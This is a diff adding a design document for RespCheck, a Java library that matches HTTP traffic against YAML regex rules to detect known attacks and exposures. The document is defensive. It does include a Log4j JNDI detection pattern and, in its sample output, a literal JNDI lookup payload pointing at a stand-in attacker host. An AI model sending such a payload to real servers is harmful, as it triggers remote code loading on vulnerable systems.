@@ -1,0 +1,302 @@
+# RespCheck 设计文档
+
+语言 Java 8。README 讲怎么用，这份文档记录内部约定。
+
+## 1. 范围
+
+提供：调用方传入请求报文和/或响应报文，返回结构化检测结果；规则用正则写在 YAML 里，改规则不用改代码；内置规则开箱可用，也能传外部规则文件。
+
+不提供：抓包与主动请求、gzip/base64 解码、JSON/XML 结构化解析、漏洞利用生成、版本区间判定。
+
+## 2. 对外 API
+
+对外只有两个静态方法：
+
+```java
+package com.intertraveler.respcheck;
+
+public final class RespCheck {
+
+    private RespCheck() {}
+
+    /** 用内置规则扫描。 */
+    public static ScanResult scan(String request, String response) {
+        return scan(request, response, null);
+    }
+
+    /** 用指定规则扫描；rulesPath 为 null 时只用内置规则。 */
+    public static ScanResult scan(String request, String response, String rulesPath);
+}
+```
+
+`request` / `response` 传 `null` 表示不扫这一侧。`rulesPath` 可以是单个 YAML 文件，也可以是目录，目录下所有 `*.yaml` / `*.yml` 合并成一份规则集。
+
+结果用 `result.toJson()` 或 `result.toPrettyJson()` 取 JSON。
+
+除调用方传错类型外，库不抛异常。规则加载失败、正则编译失败、报文不是合法 HTTP，都降级成 `ScanResult.errors` 里的条目。
+
+固定行为不开放成参数：
+
+| 事项 | 取值 |
+|---|---|
+| 扫描段 | 4 段全扫，规则级 `targets` 可以再缩小范围 |
+| 严重级过滤 | 不过滤，finding 里也不带 `severity` |
+| 命中片段 | 每个最长 500 字符，超出截断 |
+| 结果排序 | `severity` 降序 → `id` 升序 → `target` 升序 |
+| 报文字符集 | 输入统一是 `String`，解码由调用方负责 |
+| 规则筛选 | 无，需要裁剪就在外部规则文件里处理 |
+
+## 3. 数据模型
+
+不可变 final class + final 字段 + JavaBean getter，Jackson 按 getter 序列化，字段名即 JSON 键。Java 8 没有 record，也不引入 Lombok。
+
+```java
+public enum Severity {
+    CRITICAL, HIGH, MEDIUM, LOW, INFO;
+
+    /** 允许 YAML 写小写形式，如 severity: critical。 */
+    @JsonCreator
+    public static Severity fromString(String value) {
+        return value == null ? null : Severity.valueOf(value.trim().toUpperCase(Locale.ROOT));
+    }
+
+    @JsonValue
+    public String json() {
+        return name().toLowerCase(Locale.ROOT);
+    }
+}
+```
+
+`Rule` 的字段：`id`、`severity`、`category`、`patterns`、`excludes`、`targets`、`tags`、`description`。`severity` 没写时按 `MEDIUM` 处理，`category` 没写时为空。
+
+`Finding` 的字段：`id`、`targets`、`match`、`tags`、`description`。
+
+`ScanResult` 的字段：`findings`、`errors`，另提供 `toJson()` 和 `toPrettyJson()`。
+
+`ScanResult.ScanError` 的字段：`stage`、`source`、`ruleId`、`message`。
+
+- `stage` 只有三种：`rule_load`（文件读不到、YAML 解析不了）、`rule_validate`（规则字段不合法）、`rule_compile`（正则编译失败）
+- `source` 是内置规则文件名（如 `rules/log4j.yaml`）或外部规则路径
+- `ruleId` 无法确定时为 null，序列化时不输出该键
+
+## 4. 报文切分
+
+每份报文切成头部段和体段，四个扫描段：
+
+```
+request.headers   request.body   response.headers   response.body
+```
+
+切分规则：
+
+1. 以第一个空行为界，优先 `\r\n\r\n`，其次 `\n\n`
+2. 空行前是头部段，空行后是体段
+3. 没有空行就整份当作体段，不报错
+4. 输入是 `String`，字节流由调用方按 UTF-8 解码后传入
+
+## 5. 规则
+
+### 5.1 文件组织
+
+一个文件放一组规则，按产品分组，不按 CVE 拆。内置规则放在 `rules/` 目录下：
+
+```
+rules/
+  log4j.yaml         # Apache Log4j2
+  shiro.yaml         # Apache Shiro
+  apache.yaml        # Apache HTTP Server / Tomcat
+  spring.yaml        # Spring / Spring Cloud
+  middleware.yaml    # Nacos / Druid / Jenkins / Elasticsearch / Arthas
+  exposure.yaml      # 敏感信息暴露、通用凭据与版本指纹
+  fastjson.yaml      # Alibaba Fastjson
+  struts2.yaml       # Apache Struts2
+  weblogic.yaml      # Oracle WebLogic Server
+  app-server.yaml    # JBoss / Jetty / JSF / Solr / GeoServer / OFBiz
+  php.yaml           # PHP / PHPUnit
+  thinkphp.yaml      # ThinkPHP
+  web-framework.yaml # Django / Rails / Flask
+  app-platform.yaml  # Grafana / Confluence / Kibana / Mongo Express 等
+  test.yaml          # 测试夹具（RC-TEST-*）
+```
+
+加载器扫描 `rules/` 下所有 `*.yaml` / `*.yml`，按文件名升序合并。外部规则走同一条路径：给文件就读文件，给目录就合并目录下的 YAML。
+
+### 5.2 字段
+
+| 字段 | 必填 | 说明 |
+|---|---|---|
+| `id` | 是 | 规则 ID，唯一，同时作为显示名 |
+| `patterns` | 是 | 命中正则列表，任一命中即算命中 |
+| `description` | 是 | 规则描述，原样出现在输出的 finding 里 |
+| `severity` | 否 | `critical` / `high` / `medium` / `low` / `info`，缺省按 `medium` 处理 |
+| `category` | 否 | 分类，如 `injection` / `version` / `exposure` / `misconfig`，缺省为空 |
+| `excludes` | 否 | 排除正则，默认空 |
+| `targets` | 否 | 限定扫描段，默认全部 |
+| `tags` | 否 | 任意 `key:value`，默认空 |
+
+未知字段一律忽略，规则文件可以向前兼容。`version` 字段只作注释，不参与逻辑。
+
+`tags` 库不做任何特殊处理，原样透传：
+
+```yaml
+tags: ["cve:CVE-2021-44228", "cwe:CWE-917", "product:log4j2", "method:payload"]
+```
+
+### 5.3 匹配语义
+
+正向：对每个（扫描段 × 规则），用 `patterns` 逐条匹配该段文本。每次命中产生一条独立 finding。
+
+负向（段级）：规则 `excludes` 中任一正则在这段的任意位置命中，该规则在这段的全部命中都不产出 finding。
+
+排除语义只有段级这一档，没有第二种。
+
+### 5.4 校验
+
+加载时逐条校验，不通过就跳过该条并记一条 error：
+
+1. `id` 必填且非空
+2. `description` 必填且非空白
+3. `patterns` 非空，元素是非空字符串，单个长度不超过 1000
+4. `targets` 元素必须是四个合法段名之一
+5. 正则必须能编译
+6. ReDoS 启发式：拒绝明显的嵌套量词形态（`(a+)+`、`(.*)*` 等）
+
+`severity` 写了必须是五个枚举值之一，缺省归一为 `medium`。
+
+### 5.5 加载与合并
+
+```
+读内置 rules/ 下所有 *.yaml（按文件名升序）
+        ↓
+rulesPath 非空时读外部文件或目录，读取失败记 error，内置继续
+        ↓
+按 id 合并，同 id 做字段级合并
+        ↓
+逐条校验 → 编译正则（patterns + excludes）
+        ↓
+按 severity 降序、id 升序排列
+```
+
+同 id 合并是字段级的：外部规则写了哪些字段就覆盖哪些字段，没写的沿用内置。
+
+```yaml
+# 内置 RC-JVM-LOG4J-JNDI 的 severity / category / description / tags / targets / excludes 保留，
+# 只有 patterns 被替换
+- id: RC-JVM-LOG4J-JNDI
+  patterns:
+    - '\$\{jndi:(?:ldap|ldaps|rmi|dns|java)://[^}\s]+'
+```
+
+实现上规则在加载期先以 `Map`（Jackson `JsonNode`）保存，合并后再绑定成 `Rule` 对象，这样字段缺失和字段为空能区分开。合并顺序固定，同样的文件集合总是得到同样的规则集。
+
+### 5.6 同一漏洞的多种检测方法
+
+判据：语义相同就用一条规则多个 `pattern`，语义不同就拆成两条规则，用同一个 `cve:` tag 关联。
+
+原因是一条规则的 `patterns` 共享同一套 `severity` / `category` / `targets` / `excludes`，检测逻辑不同就表达不出来。
+
+| 情形 | 写法 |
+|---|---|
+| 同一检测点的不同变体（协议名变体、插入空白绕过） | 一条规则，`patterns` 列多条 |
+| 不同检测逻辑（载荷特征 / 版本指纹 / 默认密钥） | 两条规则，`id` 加方法后缀，`tags` 里写同一个 `cve:` |
+
+库不按 CVE 聚合，聚合是调用方的策略。
+
+## 6. 输出结构
+
+顶层只有 `findings` 和 `errors` 两个字段：
+
+```json
+{
+  "findings": [
+    {
+      "id": "RC-JVM-LOG4J-JNDI",
+      "targets": ["request.body"],
+      "match": "${jndi:ldap://evil.example/a}",
+      "tags": ["cve:CVE-2021-44228", "cve:CVE-2021-45046", "cwe:CWE-917"],
+      "description": "检测 ${jndi:...} 查找表达式，命中通常意味着 Log4j2 JNDI 注入可利用"
+    }
+  ],
+  "errors": [
+    { "stage": "rule_compile", "source": "/rules/ext.yaml", "ruleId": "RC-BAD", "message": "invalid regex in 'patterns': ..." }
+  ]
+}
+```
+
+finding 的字段：
+
+| 字段 | 类型 | 说明 |
+|---|---|---|
+| `id` | string | 命中的规则 ID |
+| `targets` | string[] | 命中的扫描段，一次命中只涉及一个段 |
+| `match` | string | 命中的文本片段，最长 500 字符 |
+| `tags` | string[] | 规则 tags，原样透传 |
+| `description` | string | 规则描述，原样透传 |
+
+一条 finding 对应一次命中：
+
+- 同一规则在请求体和响应体都命中，两条 finding，`targets` 不同
+- 同一规则在同一段命中两处不同内容，两条 finding，`match` 不同
+- 同一规则在同一段命中相同内容，去重后一条
+
+去重键 = `id` + `target` + `match`。
+
+其它约定：
+
+- 不输出统计信息，需要分布就自己按 `tags` 聚合
+- `severity` / `category` 只存在于规则定义里，不进 finding。`severity` 用于排序，`category` 只是规则作者的分类标记
+- 不输出命中偏移和行号，位置由 `match` 片段体现
+- 不用固定的 `cve` 字段。漏洞、敏感信息、版本指纹、配置缺陷共用一套字段，具体标识全放 `tags`
+
+## 7. 代码结构与构建
+
+```
+RespCheck/
+  pom.xml
+  README.md
+  DESIGN.md
+  examples/
+    ext-rules.yaml         # 外部规则示例：覆盖内置 + 新增
+    internal-rules.yaml    # 外部规则集示例：多条规则 + 多 targets + excludes
+  src/main/java/com/intertraveler/respcheck/
+    RespCheck.java      # 入口：两个 scan 重载
+    ScanResult.java     # 结果类（含 ScanError）+ toJson / toPrettyJson
+    Finding.java        # 单条命中
+    Rule.java           # 规则 + Severity 枚举
+    RuleLoader.java     # YAML 读取、合并、校验、编译
+    MessageParser.java  # 报文切分
+    Engine.java         # 匹配引擎：去重、排序
+  src/main/resources/rules/   # 见 §5.1
+  src/test/java/com/intertraveler/respcheck/
+    RespCheckTest.java         # API 与引擎通用行为
+    RespCheckBoundaryTest.java # 边界场景：空输入、无分隔符、截断、排序、外部规则
+    RuleLoaderTest.java        # 规则加载、合并、校验
+    MessageParserTest.java     # 报文切分
+    TestSupport.java           # 测试公用工具
+    <产品>RuleTest.java        # rules/ 下每个 YAML 一个测试类
+```
+
+依赖：运行期只有 `jackson-databind` 和 `jackson-dataformat-yaml`，版本由 `jackson-bom` 统一管控，改一处 `jackson.version` 即可，`core` / `annotations` / `databind` 不会漂移。Jackson 2.x 保持 Java 8 基线（字节码 major 52），Jackson 3.x 要求 Java 17，用不了，所以版本不要越过 2.x 末尾。测试期加 JUnit 5。
+
+规则合并用的是 `ObjectNode.properties()`，Jackson 2.19 起才替换已弃用的 `fields()`，所以 Jackson 版本不要低于 2.19。
+
+构建：`mvn -q package`，产物在 `target/` 下，文件名跟 pom 里的版本号走。pom 里用 `<source>1.8</source><target>1.8</target>`，用 JDK 9+ 构建时改成 `<maven.compiler.release>8</maven.compiler.release>` 可以避免 bootclasspath 警告。
+
+## 8. 测试
+
+JUnit 5。
+
+- `RespCheckTest`：API 与引擎通用行为，含 null 与空串、头体切分、段级排除、`targets` 限定、同规则多处命中产出多条 finding、去重、排序、片段截断、JSON 结构、普通流量零误报
+- `RespCheckBoundaryTest`：边界场景，含只传一侧报文、没有空行分隔、只有 LF 换行、四个扫描段各命中一次、排除抑制、去重、排序、外部规则集与外部文件缺失
+- `RuleLoaderTest`：YAML 解析、同 id 字段级合并、字段校验（`description` 缺失、`severity` 非法）、正则编译失败隔离、ReDoS 拦截、外部路径缺失与 YAML 格式错误降级
+- `MessageParserTest`：头体切分、无空行、只有头、null 输入、只按第一个空行切分
+- `<产品>RuleTest`：`rules/` 下每个产品 YAML 一个测试类，逐条覆盖该文件的规则，并用 `TestSupport` 里的普通业务流量素材做误报回归。`test.yaml` 没有单独的测试类，它的 `RC-TEST-*` 夹具由上面的通用测试覆盖
+
+## 9. 已知限制
+
+1. `java.util.regex` 没有单次匹配超时，超长报文配病态正则仍可能耗时。靠 §5.4 的启发式拦截兜底，规则文件应来自可信来源
+2. 不解码 gzip / chunked / base64，压缩报文基本不会被命中
+3. 匹配基于整段文本，不做 JSON/XML 字段级定位，也不输出偏移和行号
+4. 不做版本区间判定，版本类规则由正则自行约束
+5. 输入是 `String`，字节流解码由调用方负责
+6. finding 不带 `severity` / `category`，需要时按 `id` 回查规则文件
